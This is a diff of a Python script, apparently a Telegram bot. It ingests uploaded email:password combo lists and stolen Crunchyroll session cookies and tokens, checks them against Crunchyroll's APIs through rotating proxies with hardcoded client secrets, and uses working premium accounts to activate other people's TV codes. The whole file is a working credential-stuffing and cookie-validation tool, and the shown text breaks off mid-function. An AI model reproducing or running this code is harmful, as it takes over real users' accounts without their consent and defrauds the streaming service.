@@ -1,660 +1,452 @@
-import asyncio
-import io
-import json
+#!/usr/bin/env python3
+"""
+Crunchyroll Bot Engine: Zero-Scan Upload + Live Scan on TV Activate + Detailed Debugger
+"""
+
 import os
-import random
 import re
-import string
-import sys
-import threading
+import json
 import uuid
+import time
+import math
+import base64
+import shutil
 import zipfile
-from datetime import datetime
+import logging
+from pathlib import Path
+from datetime import datetime, timezone
+from typing import Tuple, Optional, Dict
 
 import requests
-from urllib3.exceptions import InsecureRequestWarning
-from telegram import Update
-from telegram.ext import Application, CommandHandler, ContextTypes
-from telegram.constants import ParseMode
 
-requests.packages.urllib3.disable_warnings(category=InsecureRequestWarning)
+requests.packages.urllib3.disable_warnings()
 
-# ==========================================
-# CONFIG (Environment Variables + Defaults)
-# ==========================================
-BOT_TOKEN = os.environ.get("BOT_TOKEN", "").strip()
-ADMIN_IDS = [
-    int(x.strip())
-    for x in os.environ.get("ADMIN_IDS", "6177293322").split(",")
-    if x.strip().lstrip("-").isdigit()
-]
+# ==============================================================================
+# CONFIGURATION & DEBUGGING SETUP
+# ==============================================================================
+DEBUG = True  # TV activation aur API calls ke detailed logs ke liye True rakhein
 
-VAULT_DIR = os.environ.get("VAULT_DIR", "cr_vault").strip() or "cr_vault"
-PROXY_FILE = os.environ.get("PROXY_FILE", "proxy.txt").strip() or "proxy.txt"
-REQUEST_TIMEOUT = 15
+BASE_DIR = Path(__file__).resolve().parent
+SAVED_COOKIES_DIR = BASE_DIR / "saved_cookies"
+WORKING_COOKIES_DIR = BASE_DIR / "working_cookies"
+DEAD_COOKIES_DIR = BASE_DIR / "dead_cookies"
 
-CR_API_HOST = "https://beta-api.crunchyroll.com"
-CR_WEB_HOST = "https://www.crunchyroll.com"
-CR_CLIENT_ID = "rjs0ltx0dbwkliwxdzdf"
-CR_CLIENT_SECRET = "4V7rf21-UFXeZ-5XAd0X_QPwr1gu_i1s"
+for d in (SAVED_COOKIES_DIR, WORKING_COOKIES_DIR, DEAD_COOKIES_DIR):
+    d.mkdir(parents=True, exist_ok=True)
 
-APP_UA = "Crunchyroll/ANDROIDTV/3.65.0_22347 (Android 10; en-US; sdk_google_atv_x86)"
-WEB_UA = (
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
-    "AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36"
+# Logging setup (Console + debug_tv.log file)
+logging.basicConfig(
+    level=logging.DEBUG if DEBUG else logging.INFO,
+    format="%(asctime)s [%(levelname)s] %(message)s",
+    handlers=[
+        logging.StreamHandler(),
+        logging.FileHandler(BASE_DIR / "debug_tv.log", encoding="utf-8")
+    ]
 )
+log = logging.getLogger("CrunchyTV")
 
-PLAN_BY_STREAMS = {"1": "Fan", "4": "Mega Fan", "6": "Ultimate Fan"}
+# Crunchyroll Endpoints
+TOKEN_URL = "https://beta-api.crunchyroll.com/auth/v1/token"
+ME_URL = "https://beta-api.crunchyroll.com/accounts/v1/me"
+SUBS_V4_URL = "https://beta-api.crunchyroll.com/subs/v4/accounts/{account_id}/subscriptions"
+SUBS_3P_URL = "https://beta-api.crunchyroll.com/subs/v1/subscriptions/{external_id}/third_party_products"
+TV_ACTIVATE_URL = "https://www.crunchyroll.com/auth/v1/device"
+BASIC_AUTH = "Basic bm9haWhkZXZtXzZpeWcwYThsMHE6"
 
-vault_lock = threading.Lock()
-stats_lock = threading.Lock()
-
-stats = {
-    "total_logins": 0,
-    "successful": 0,
-    "failed": 0,
-    "codes_rejected": 0,
-    "started_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-}
-
-
-# ==========================================
-# OPTIONAL PROXY LOADER (Manual only — no scraping)
-# ==========================================
-def parse_proxy_line(line: str):
-    line = (line or "").strip()
-    if not line or line.startswith("#"):
-        return None
-    line = re.sub(r"^([a-zA-Z][a-zA-Z0-9+.-]*):/+", r"\1://", line)
-    m = re.match(
-        r"^(?P<scheme>https?|socks5h?|socks4a?)://"
-        r"(?:(?P<user>[^:@\s]+):(?P<password>[^@\s]+)@)?"
-        r"(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+)$",
-        line,
-        re.IGNORECASE,
-    )
-    if m:
-        d = m.groupdict()
-        host = d["host"].strip("[]")
-        url = (
-            f"{d['scheme']}://{d['user']}:{d['password']}@{host}:{d['port']}"
-            if d.get("user")
-            else f"{d['scheme']}://{host}:{d['port']}"
-        )
-        return {"http": url, "https": url}
-    m = re.match(r"^(?P<user>[^:@\s]+):(?P<password>[^@\s]+)@(?P<host>[^:\s]+):(?P<port>\d+)$", line)
-    if m:
-        d = m.groupdict()
-        url = f"http://{d['user']}:{d['password']}@{d['host']}:{d['port']}"
-        return {"http": url, "https": url}
-    m = re.match(r"^(?P<host>[^:\s]+):(?P<port>\d+)$", line)
-    if m:
-        d = m.groupdict()
-        url = f"http://{d['host']}:{d['port']}"
-        return {"http": url, "https": url}
-    parts = line.split(":")
-    if len(parts) == 4:
-        a, b, c, d = parts
-        if b.isdigit() and not d.isdigit():
-            url = f"http://{c}:{d}@{a}:{b}"
-            return {"http": url, "https": url}
-        if d.isdigit() and not b.isdigit():
-            url = f"http://{a}:{b}@{c}:{d}"
-            return {"http": url, "https": url}
-    return None
+SESSION = requests.Session()
+ADAPTER = requests.adapters.HTTPAdapter(pool_connections=20, pool_maxsize=20, max_retries=0)
+SESSION.mount("https://", ADAPTER)
 
 
-def load_proxies():
-    proxies = []
-    env_p = os.environ.get("PROXY_LIST", "").strip()
-    if env_p:
-        for line in re.split(r"[\r\n,|]+", env_p):
-            p = parse_proxy_line(line)
-            if p:
-                proxies.append(p)
-        if proxies:
-            return proxies
-    if os.path.exists(PROXY_FILE):
-        with open(PROXY_FILE, "r", encoding="utf-8", errors="ignore") as f:
-            for line in f:
-                p = parse_proxy_line(line)
-                if p:
-                    proxies.append(p)
-    return proxies
-
-
-proxies_list = load_proxies()
-
-
-# ==========================================
-# ACCOUNT / COOKIE PARSER (email:pass, etp_rt, or Bearer token)
-# ==========================================
-EMAIL_PASS_RE = re.compile(r"([A-Za-z0-9._%+\-]+@[A-Za-z0-9.\-]+\.[A-Za-z]{2,}):([^\s\"'<>,]{3,128})")
-JWT_RE = re.compile(r"eyJ[A-Za-z0-9_\-]{10,}\.[A-Za-z0-9_\-]{10,}\.[A-Za-z0-9_\-]{5,}")
-ETP_RT_RE = re.compile(r"etp_rt[\"'\s:=]+([A-Za-z0-9+/=._\-]{16,})", re.I)
-
-
-def extract_cr_accounts(content: str) -> list:
-    """Extracts email:pass, etp_rt cookie, or JWT tokens from any text/json/netscape file."""
-    if not content:
-        return []
-    found = []
-    seen = set()
-
-    # 1. Netscape cookie line (etp_rt)
+# ==============================================================================
+# 1. SMART COOKIE PARSER (9-Method Extractor)
+# ==============================================================================
+def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
+    cookies = {}
     for line in content.splitlines():
         line = line.strip()
-        if not line or (line.startswith("#") and not line.startswith("#HttpOnly_")):
-            continue
-        parts = line.split("\t")
-        if len(parts) >= 7 and parts[5].strip().lower() == "etp_rt":
-            val = parts[6].strip()
-            if val and ("cookie", val) not in seen:
-                seen.add(("cookie", val))
-                found.append({"type": "cookie", "value": val})
-
-    # 2. JSON cookie array
-    s = content.strip()
-    if s.startswith("[") or s.startswith("{"):
-        try:
-            data = json.loads(s)
-            items = data if isinstance(data, list) else (data.get("cookies") or [data])
-            if isinstance(items, list):
-                for item in items:
-                    if isinstance(item, dict) and str(item.get("name", "")).lower() == "etp_rt":
-                        val = str(item.get("value", "")).strip()
-                        if val and ("cookie", val) not in seen:
-                            seen.add(("cookie", val))
-                            found.append({"type": "cookie", "value": val})
-        except Exception:
-            pass
-
-    # 3. email:pass lines
-    for m in EMAIL_PASS_RE.finditer(content):
-        email, pw = m.group(1), m.group(2)
-        key = ("email", email.lower())
-        if key not in seen:
-            seen.add(key)
-            found.append({"type": "email", "value": email, "password": pw})
-
-    # 4. Raw etp_rt=...
-    for m in ETP_RT_RE.finditer(content):
-        val = m.group(1).strip()
-        if ("cookie", val) not in seen:
-            seen.add(("cookie", val))
-            found.append({"type": "cookie", "value": val})
-
-    # 5. Raw JWT access token
-    for m in JWT_RE.finditer(content):
-        val = m.group(0)
-        if ("token", val) not in seen:
-            seen.add(("token", val))
-            found.append({"type": "token", "value": val})
-
-    return found
-
-
-# ==========================================
-# CRUNCHYROLL AUTH & TV ACTIVATION
-# ==========================================
-def get_bearer_token(cred: dict, proxy: dict = None) -> dict:
-    ctype = cred.get("type")
-    if ctype == "token":
-        return {"ok": True, "token": cred.get("value", "")}
-
-    if ctype == "email":
-        try:
-            r = requests.post(
-                f"{CR_API_HOST}/auth/v1/token",
-                data={
-                    "grant_type": "password",
-                    "username": cred.get("value", ""),
-                    "password": cred.get("password", ""),
-                    "scope": "offline_access",
-                    "client_id": CR_CLIENT_ID,
-                    "client_secret": CR_CLIENT_SECRET,
-                    "device_type": "Google SDK built for x86",
-                    "device_id": str(uuid.uuid4()),
-                    "device_name": "sdk_google_atv_x86",
-                },
-                headers={
-                    "User-Agent": APP_UA,
-                    "Accept": "application/json",
-                    "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
-                    "ETP-Anonymous-ID": str(uuid.uuid4()),
-                },
-                proxies=proxy,
-                timeout=REQUEST_TIMEOUT,
-                verify=False,
-            )
-            if r.status_code == 200:
-                tok = r.json().get("access_token")
-                if tok:
-                    return {"ok": True, "token": tok}
-            return {"ok": False, "error": f"Login failed (HTTP {r.status_code})"}
-        except Exception as e:
-            return {"ok": False, "error": str(e)}
-
-    if ctype == "cookie":
-        try:
-            r = requests.post(
-                f"{CR_API_HOST}/auth/v1/token",
-                data={
-                    "grant_type": "etp_rt_cookie",
-                    "device_id": str(uuid.uuid4()),
-                    "device_type": "Firefox on Windows",
-                },
-                headers={
-                    "User-Agent": WEB_UA,
-                    "Accept": "application/json",
-                    "Content-Type": "application/x-www-form-urlencoded",
-                    "Origin": CR_WEB_HOST,
-                    "Referer": f"{CR_WEB_HOST}/",
-                },
-                cookies={"etp_rt": cred.get("value", "")},
-                proxies=proxy,
-                timeout=REQUEST_TIMEOUT,
-                verify=False,
-            )
-            if r.status_code == 200:
-                tok = r.json().get("access_token")
-                if tok:
-                    return {"ok": True, "token": tok}
-            return {"ok": False, "error": f"Cookie expired (HTTP {r.status_code})"}
-        except Exception as e:
-            return {"ok": False, "error": str(e)}
-
-    return {"ok": False, "error": "Unsupported account format"}
-
-
-def fetch_cr_subscription(bearer: str, proxy: dict = None) -> dict:
-    info = {"subscribed": False, "plan": "Free", "country": "Unknown", "expiry": "N/A"}
-    hdrs = {"Authorization": f"Bearer {bearer}", "User-Agent": WEB_UA, "Accept": "application/json"}
-    try:
-        me_r = requests.get(f"{CR_API_HOST}/accounts/v1/me", headers=hdrs, proxies=proxy, timeout=REQUEST_TIMEOUT, verify=False)
-        if me_r.status_code != 200:
-            return info
-        me = me_r.json()
-        ext_id = me.get("external_id", "")
-        acc_id = me.get("account_id", "")
-        if not ext_id:
-            return info
-
-        ben_r = requests.get(
-            f"{CR_API_HOST}/subs/v1/subscriptions/{ext_id}/benefits",
-            headers=hdrs,
-            proxies=proxy,
-            timeout=REQUEST_TIMEOUT,
-            verify=False,
-        )
-        if ben_r.status_code == 200 and "concurrent_streams" in ben_r.text:
-            info["subscribed"] = True
-            m_st = re.search(r'"concurrent_streams\.(\d+)"', ben_r.text)
-            if m_st:
-                info["plan"] = PLAN_BY_STREAMS.get(m_st.group(1), f"Premium ({m_st.group(1)} Streams)")
+        if not line or line.startswith(("#", "//")):
+            if line.startswith("#HttpOnly_"):
+                line = line[10:]
             else:
-                info["plan"] = "Premium"
-            m_cc = re.search(r'"subscription_country"\s*:\s*"([^"]+)"', ben_r.text)
-            if m_cc:
-                info["country"] = m_cc.group(1).upper()
+                continue
+        parts = line.split("\t")
+        if len(parts) >= 7 and parts[5].strip():
+            cookies[parts[5].strip()] = parts[6].strip()
+        elif len(parts) >= 2 and parts[0].strip():
+            cookies[parts[0].strip()] = parts[1].strip()
+        elif "=" in line and not line.startswith("{"):
+            for pair in line.split(";"):
+                if "=" in pair:
+                    k, _, v = pair.strip().partition("=")
+                    if k.strip() and v.strip():
+                        cookies[k.strip()] = v.strip()
 
-        if acc_id and info["subscribed"]:
-            s3_r = requests.get(
-                f"{CR_API_HOST}/subs/v3/subscriptions/{acc_id}",
-                headers=hdrs,
-                proxies=proxy,
-                timeout=REQUEST_TIMEOUT,
-                verify=False,
-            )
-            if s3_r.status_code == 200:
-                m_exp = re.search(r'"expiration_date"\s*:\s*"([^T"]+)', s3_r.text)
-                if m_exp:
-                    info["expiry"] = m_exp.group(1)
-    except Exception:
-        pass
-    return info
+    # Regex etp_rt
+    if "etp_rt" not in cookies:
+        for pat in [
+            r'etp_rt[=\s]+([a-f0-9-]{36})',
+            r'etp_rt["\']?\s*:\s*["\']([^"\']+)',
+            r'rt_id["\']?\s*:\s*["\']([^"\']+)',
+        ]:
+            m = re.search(pat, content, re.IGNORECASE)
+            if m and len(m.group(1).strip()) >= 20:
+                cookies["etp_rt"] = m.group(1).strip()
+                break
 
-
-def pair_crunchyroll_tv(bearer: str, tv_code: str, proxy: dict = None) -> dict:
-    code = re.sub(r"[^A-Za-z0-9]", "", tv_code or "").upper().strip()
-    if len(code) != 6:
-        return {"success": False, "error": "Invalid TV code! Enter 6 alphanumeric characters."}
-
-    hdrs = {
-        "Authorization": f"Bearer {bearer}",
-        "User-Agent": WEB_UA,
-        "Accept": "application/json, text/plain, */*",
-        "Content-Type": "application/json",
-        "Origin": CR_WEB_HOST,
-        "Referer": f"{CR_WEB_HOST}/activate",
-    }
-    last_err = "TV activation failed"
-    for base in (CR_WEB_HOST, CR_API_HOST):
+    # JWT Decode fallback
+    jwt_match = re.search(r'etp_jwt[=\s":]+(eyJ[^\s;"\']+)', content)
+    if jwt_match:
+        jwt_val = jwt_match.group(1).strip()
         try:
-            r = requests.post(
-                f"{base}/auth/v1/device",
-                json={"user_code": code},
-                headers=hdrs,
-                proxies=proxy,
-                timeout=REQUEST_TIMEOUT,
-                verify=False,
-            )
-            if r.status_code in (200, 201, 204):
-                return {"success": True, "device": "Smart TV"}
-            try:
-                j = r.json()
-                err_msg = j.get("code") or j.get("error") or j.get("message") or f"HTTP {r.status_code}"
-            except Exception:
-                err_msg = f"HTTP {r.status_code}"
-            last_err = str(err_msg)
-            if any(k in last_err.lower() for k in ("invalid", "expired", "not_found", "user_code")):
-                return {"success": False, "error": "Invalid or expired TV code"}
-        except Exception as e:
-            last_err = str(e)
-    return {"success": False, "error": last_err}
-
-
-# ==========================================
-# VAULT HELPERS (Same as PrimeVideoTV.py)
-# ==========================================
-def get_vault_files():
-    if not os.path.exists(VAULT_DIR):
-        return []
-    return [f for f in os.listdir(VAULT_DIR) if f.lower().endswith(".json")]
-
-
-def count_vault_accounts():
-    return len(get_vault_files())
-
-
-def pop_random_vault_account():
-    with vault_lock:
-        files = get_vault_files()
-        if not files:
-            return None, None
-        filename = random.choice(files)
-        filepath = os.path.join(VAULT_DIR, filename)
-        try:
-            with open(filepath, "r", encoding="utf-8") as f:
-                data = json.load(f)
-            os.remove(filepath)
-            return filename, data
-        except Exception:
-            return None, None
-
-
-def process_cr_tv_login(tv_code: str) -> dict:
-    max_attempts = min(30, max(count_vault_accounts(), 1))
-    attempts = 0
-
-    while attempts < max_attempts:
-        attempts += 1
-        filename, cred = pop_random_vault_account()
-        if not filename or not cred:
-            return {"success": False, "error": "no_accounts"}
-
-        proxy = random.choice(proxies_list) if proxies_list else None
-        auth = get_bearer_token(cred, proxy)
-        if not auth.get("ok"):
-            continue
-
-        bearer = auth["token"]
-        sub = fetch_cr_subscription(bearer, proxy)
-        if not sub.get("subscribed"):
-            continue
-
-        res = pair_crunchyroll_tv(bearer, tv_code, proxy)
-        res["plan"] = sub.get("plan", "Premium")
-        res["country"] = sub.get("country", "Unknown")
-        res["expiry"] = sub.get("expiry", "N/A")
-        return res
-
-    return {"success": False, "error": "all_dead"}
-
-
-# ==========================================
-# TELEGRAM HANDLERS
-# ==========================================
-BRAILLE_FRAMES = ["⠋", "⠙", "⠹", "⠸", "⠼", "⠴", "⠦", "⠧", "⠇", "⠏"]
-
-
-async def animate_message(context: ContextTypes.DEFAULT_TYPE, chat_id: int, message_id: int, stop_event: asyncio.Event):
-    idx = 0
-    while not stop_event.is_set():
-        frame = BRAILLE_FRAMES[idx % len(BRAILLE_FRAMES)]
-        try:
-            await context.bot.edit_message_text(
-                chat_id=chat_id,
-                message_id=message_id,
-                text=f"{frame} Pairing Crunchyroll TV...\n\nPlease wait...",
-            )
+            payload = jwt_val.split(".")[1]
+            payload += "=" * (4 - len(payload) % 4)
+            data = json.loads(base64.b64decode(payload))
+            if data.get("rt_id") and "etp_rt" not in cookies:
+                cookies["etp_rt"] = data["rt_id"]
+            if data.get("device_id") and "device_id" not in cookies:
+                cookies["device_id"] = data["device_id"]
         except Exception:
             pass
-        idx += 1
-        await asyncio.sleep(0.4)
+
+    # UUID fallback
+    uuid_pat = r'\b([a-f0-9]{8}-[a-f0-9]{4}-[a-f0-9]{4}-[a-f0-9]{4}-[a-f0-9]{12})\b'
+    if "etp_rt" not in cookies and filename:
+        m = re.search(uuid_pat, filename, re.IGNORECASE)
+        if m:
+            cookies["etp_rt"] = m.group(1)
+    if "etp_rt" not in cookies:
+        matches = re.findall(uuid_pat, content, re.IGNORECASE)
+        if matches:
+            cookies["etp_rt"] = matches[0]
+
+    return cookies
 
 
-async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user = update.effective_user
-    vault_count = count_vault_accounts()
-    await update.message.reply_text(
-        f"👋 <b>Hey {user.first_name}!</b>\n\n"
-        f"🍥 <b>Crunchyroll TV Login Bot</b>\n\n"
-        f"📺 Use <code>/tv ABCD12</code> to pair your Smart TV\n"
-        f"🗄️ Accounts in vault: <b>{vault_count}</b>\n\n"
-        f"<i>Send your 6-character TV code and I'll activate it!</i>",
-        parse_mode=ParseMode.HTML,
-        reply_to_message_id=update.message.message_id,
-    )
+# ==============================================================================
+# 2. ZERO-SCAN BOT UPLOAD HANDLER (Seedha Save, No API Check)
+# ==============================================================================
+def save_uploaded_cookies(file_path: str) -> Dict[str, int]:
+    """
+    Bot mein upload ki gayi file (.txt / .json / .lce / .zip) ko bina check kiye
+    seedha SAVED_COOKIES_DIR mein save karta hai.
+    """
+    p = Path(file_path)
+    saved_count = 0
+    skipped_count = 0
+    valid_exts = (".txt", ".lce", ".json")
 
+    def _store_single(name: str, raw_text: str):
+        nonlocal saved_count, skipped_count
+        parsed = parse_cookies_smart(raw_text, name)
+        etp = parsed.get("etp_rt")
+        if not etp:
+            skipped_count += 1
+            return
 
-async def tv_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    chat_id = update.effective_chat.id
-    message_id = update.message.message_id
+        # Duplicate check based on etp_rt prefix
+        short_id = etp[:12]
+        for existing in SAVED_COOKIES_DIR.glob("*.txt"):
+            if short_id in existing.name:
+                skipped_count += 1
+                return
 
-    args = context.args
-    if not args:
-        await update.message.reply_text(
-            "❌ <b>Usage:</b> <code>/tv ABCD12</code>",
-            parse_mode=ParseMode.HTML,
-            reply_to_message_id=message_id,
-        )
-        return
+        clean_name = re.sub(r'[<>:"/\\|?*\x00-\x1f]', "_", Path(name).stem)
+        dest = SAVED_COOKIES_DIR / f"{clean_name}_{short_id}.txt"
+        dest.write_text(raw_text, encoding="utf-8")
+        saved_count += 1
 
-    tv_code = re.sub(r"[^A-Za-z0-9]", "", args[0]).upper()
-    if len(tv_code) != 6:
-        await update.message.reply_text(
-            "❌ TV code must be exactly <b>6 alphanumeric characters</b>",
-            parse_mode=ParseMode.HTML,
-            reply_to_message_id=message_id,
-        )
-        return
-
-    if count_vault_accounts() == 0:
-        await update.message.reply_text(
-            "😔 <b>No accounts left in vault!</b>\n\nWait for admin to upload more.",
-            parse_mode=ParseMode.HTML,
-            reply_to_message_id=message_id,
-        )
-        return
-
-    status_msg = await update.message.reply_text(
-        f"🔍 <b>Starting Crunchyroll TV pairing...</b>\n\n"
-        f"📺 Code: <code>{tv_code}</code>\n"
-        f"🗄️ Searching vault for a working Premium account...",
-        parse_mode=ParseMode.HTML,
-        reply_to_message_id=message_id,
-    )
-
-    stop_anim = asyncio.Event()
-    asyncio.create_task(animate_message(context, chat_id, status_msg.message_id, stop_anim))
-
-    result = await asyncio.to_thread(process_cr_tv_login, tv_code)
-
-    stop_anim.set()
-    await asyncio.sleep(0.45)
-
-    if result.get("success"):
-        with stats_lock:
-            stats["total_logins"] += 1
-            stats["successful"] += 1
-        response = (
-            f"✅ <b>CRUNCHYROLL TV PAIRED!</b>\n\n"
-            f"📺 Code: <code>{tv_code}</code>\n"
-            f"📦 Plan: <b>{result.get('plan', 'Premium')}</b>\n"
-            f"🌍 Country: <b>{result.get('country', 'N/A')}</b>\n"
-            f"📅 Expiry: <b>{result.get('expiry', 'N/A')}</b>\n\n"
-            f"<i>Your TV is now ready to watch Crunchyroll!</i> 🍿"
-        )
-    elif result.get("error") == "no_accounts":
-        with stats_lock:
-            stats["total_logins"] += 1
-            stats["failed"] += 1
-        response = "😔 <b>All accounts exhausted!</b>\n\nNo working accounts left in vault."
-    elif result.get("error") == "all_dead":
-        with stats_lock:
-            stats["total_logins"] += 1
-            stats["failed"] += 1
-        response = "❌ <b>No working Premium accounts found!</b>\n\nVault is now empty."
-    elif "Invalid or expired TV code" in str(result.get("error", "")):
-        with stats_lock:
-            stats["total_logins"] += 1
-            stats["codes_rejected"] += 1
-        response = (
-            f"❌ <b>Invalid or Expired TV Code</b>\n\n"
-            f"📺 Code: <code>{tv_code}</code>\n"
-            f"<i>Please check your TV screen and try again with a fresh code.</i>"
-        )
+    if p.suffix.lower() == ".zip" or zipfile.is_zipfile(p):
+        with zipfile.ZipFile(p, "r") as zf:
+            for member in zf.namelist():
+                if member.lower().endswith(valid_exts) and not member.startswith("__MACOSX"):
+                    content = zf.read(member).decode("utf-8", errors="ignore")
+                    _store_single(os.path.basename(member), content)
     else:
-        with stats_lock:
-            stats["total_logins"] += 1
-            stats["codes_rejected"] += 1
-        response = (
-            f"❌ <b>Pairing Failed</b>\n\n"
-            f"📺 Code: <code>{tv_code}</code>\n"
-            f"⚠️ Error: {result.get('error', 'Unknown')}"
-        )
+        content = p.read_text(encoding="utf-8", errors="ignore")
+        _store_single(p.name, content)
 
-    await status_msg.edit_text(response, parse_mode=ParseMode.HTML)
+    log.info(f"[UPLOAD] Saved: {saved_count} | Skipped (Invalid/Duplicate): {skipped_count}")
+    return {"saved": saved_count, "skipped": skipped_count, "total_pool": len(list(SAVED_COOKIES_DIR.glob("*.txt")))}
 
 
-async def upload_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user_id = update.effective_user.id
-    message_id = update.message.message_id
+# ==============================================================================
+# 3. LIVE CHECKER (Used on TV Activation & Original Checker Mode)
+# ==============================================================================
+def check_single_cookie_live(file_path: Path) -> Tuple[bool, Optional[Dict], str]:
+    """
+    Ek cookie file ko live check karta hai aur valid hone par access_token + details return karta hai.
+    """
+    filename = file_path.name
+    content = file_path.read_text(encoding="utf-8", errors="ignore")
+    jar = parse_cookies_smart(content, filename)
+    etp = jar.get("etp_rt")
 
-    if user_id not in ADMIN_IDS:
-        await update.message.reply_text("🚫 <b>Admin only!</b>", parse_mode=ParseMode.HTML, reply_to_message_id=message_id)
-        return
+    if not etp:
+        return False, None, "NO_ETP_RT"
 
-    doc = update.message.document or (update.message.reply_to_message.document if update.message.reply_to_message else None)
-    if not doc:
-        await update.message.reply_text(
-            "📎 <b>Usage:</b> Reply to a <code>.zip</code>, <code>.txt</code>, or <code>.json</code> file with <code>/upload</code>\n\n"
-            "Supports <code>email:pass</code>, <code>etp_rt</code> cookies, or Bearer tokens.",
-            parse_mode=ParseMode.HTML,
-            reply_to_message_id=message_id,
-        )
-        return
+    dev_id = jar.get("device_id") or str(uuid.uuid4())
+    ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0"
 
-    fname = (doc.file_name or "").lower()
-    if not fname.endswith((".zip", ".txt", ".json", ".csv")):
-        await update.message.reply_text(
-            "❌ Only <b>.zip, .txt, .json, .csv</b> files are accepted!",
-            parse_mode=ParseMode.HTML,
-            reply_to_message_id=message_id,
-        )
-        return
-
-    status_msg = await update.message.reply_text("📥 <b>Downloading...</b>", parse_mode=ParseMode.HTML, reply_to_message_id=message_id)
+    headers = {
+        "User-Agent": ua,
+        "Accept": "application/json, text/plain, */*",
+        "Authorization": BASIC_AUTH,
+        "Etp-Anonymous-Id": dev_id,
+        "Origin": "https://www.crunchyroll.com",
+        "Referer": "https://www.crunchyroll.com/",
+        "Content-Type": "application/x-www-form-urlencoded",
+    }
+    data = f"device_id={dev_id}&device_type=Firefox%20on%20Windows&grant_type=etp_rt_cookie"
+    slim_cookies = {"etp_rt": etp}
+    if "device_id" in jar:
+        slim_cookies["device_id"] = jar["device_id"]
 
     try:
-        tg_file = await context.bot.get_file(doc.file_id)
-        raw_bytes = await tg_file.download_as_bytearray()
-        await status_msg.edit_text("📂 <b>Extracting accounts...</b>", parse_mode=ParseMode.HTML)
+        # Step A: Token Exchange
+        r_tok = SESSION.post(TOKEN_URL, headers=headers, data=data, cookies=slim_cookies, timeout=10)
+        if r_tok.status_code != 200:
+            log.debug(f"[CHECK:{filename}] Token HTTP {r_tok.status_code}: {r_tok.text[:150]}")
+            return False, None, f"TOKEN_HTTP_{r_tok.status_code}"
 
-        os.makedirs(VAULT_DIR, exist_ok=True)
-        extracted = []
+        tok_json = r_tok.json()
+        access_token = tok_json.get("access_token")
+        account_id = tok_json.get("account_id")
+        if not access_token or not account_id:
+            return False, None, "NO_ACCESS_TOKEN"
 
-        if fname.endswith(".zip"):
-            with zipfile.ZipFile(io.BytesIO(raw_bytes), "r") as zf:
-                for name in zf.namelist():
-                    if name.endswith("/") or name.startswith("__MACOSX") or os.path.basename(name).startswith("."):
-                        continue
-                    if not name.lower().endswith((".txt", ".json", ".csv")):
-                        continue
-                    content = zf.read(name).decode("utf-8", errors="ignore")
-                    extracted.extend(extract_cr_accounts(content))
-        else:
-            content = bytes(raw_bytes).decode("utf-8", errors="ignore")
-            extracted.extend(extract_cr_accounts(content))
+        # Step B: Profile Info
+        auth_headers = {"Authorization": f"Bearer {access_token}", "User-Agent": ua, "Accept": "application/json"}
+        r_me = SESSION.get(ME_URL, headers=auth_headers, timeout=10)
+        if r_me.status_code != 200:
+            return False, None, f"ME_HTTP_{r_me.status_code}"
 
-        added = 0
-        with vault_lock:
-            for item in extracted:
-                rand_id = "".join(random.choices(string.ascii_lowercase + string.digits, k=10))
-                dest = os.path.join(VAULT_DIR, f"cr_{rand_id}.json")
-                with open(dest, "w", encoding="utf-8") as f:
-                    json.dump(item, f)
-                added += 1
+        me = r_me.json()
+        email = me.get("email", "unknown")
+        ext_id = me.get("external_id", "")
 
-        vault_count = count_vault_accounts()
-        await status_msg.edit_text(
-            f"✅ <b>Upload complete!</b>\n\n"
-            f"📥 Added: <b>{added}</b> accounts\n"
-            f"🗄️ Total in vault: <b>{vault_count}</b>",
-            parse_mode=ParseMode.HTML,
-        )
+        # Step C: Primary Subscription Check (v4)
+        r_sub = SESSION.get(SUBS_V4_URL.format(account_id=account_id), headers=auth_headers, timeout=12)
+        if r_sub.status_code == 200:
+            subs = r_sub.json().get("subscriptions") or []
+            if subs:
+                cur = next((s for s in subs if s.get("current")), subs[0])
+                plan = cur.get("plan") or {}
+                nxt = cur.get("nextRenewalDate") or ""
+                expiry = nxt.split("T")[0] if nxt else "N/A"
+
+                if not cur.get("onHold") and not plan.get("onHold"):
+                    tier = plan.get("tier") or {}
+                    plan_name = tier.get("text") or tier.get("value") or "Premium"
+                    return True, {
+                        "email": email,
+                        "plan": plan_name,
+                        "expiry": expiry,
+                        "access_token": access_token,
+                        "account_id": account_id,
+                        "device_id": dev_id,
+                    }, "VALID_V4"
+
+        # Step D: Third-Party / Channel Subscription Fallback
+        if ext_id:
+            r_3p = SESSION.get(SUBS_3P_URL.format(external_id=ext_id), headers=auth_headers, timeout=10)
+            if r_3p.status_code == 200:
+                items = r_3p.json().get("items") or []
+                if items:
+                    item = items[0]
+                    prod = item.get("product") or {}
+                    plan_name = prod.get("name") or item.get("name") or "Channel Sub"
+                    expiry = (item.get("expiration_date") or "")[:10] or "N/A"
+                    return True, {
+                        "email": email,
+                        "plan": plan_name,
+                        "expiry": expiry,
+                        "access_token": access_token,
+                        "account_id": account_id,
+                        "device_id": dev_id,
+                    }, "VALID_3P"
+
+        return False, None, f"FREE_ACCOUNT ({email})"
+
     except Exception as e:
-        await status_msg.edit_text(f"❌ <b>Error:</b> {str(e)}", parse_mode=ParseMode.HTML)
+        log.error(f"[CHECK:{filename}] Exception: {e}")
+        return False, None, f"EXCEPTION: {str(e)[:40]}"
 
 
-async def stats_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user_id = update.effective_user.id
-    message_id = update.message.message_id
+# ==============================================================================
+# 4. TV ACTIVATOR WITH DEEP DEBUGGING
+# ==============================================================================
+def activate_tv_code(access_token: str, user_code: str, device_id: str = None) -> Tuple[bool, str, Dict]:
+    """
+    TV code ko Crunchyroll API par submit karta hai aur full debug report deta hai.
+    """
+    clean_code = re.sub(r'[^A-Z0-9]', '', user_code.strip().upper())
+    anon_id = device_id or str(uuid.uuid4())
 
-    if user_id not in ADMIN_IDS:
-        await update.message.reply_text("🚫 <b>Admin only!</b>", parse_mode=ParseMode.HTML, reply_to_message_id=message_id)
-        return
+    debug_info = {
+        "input_code": user_code,
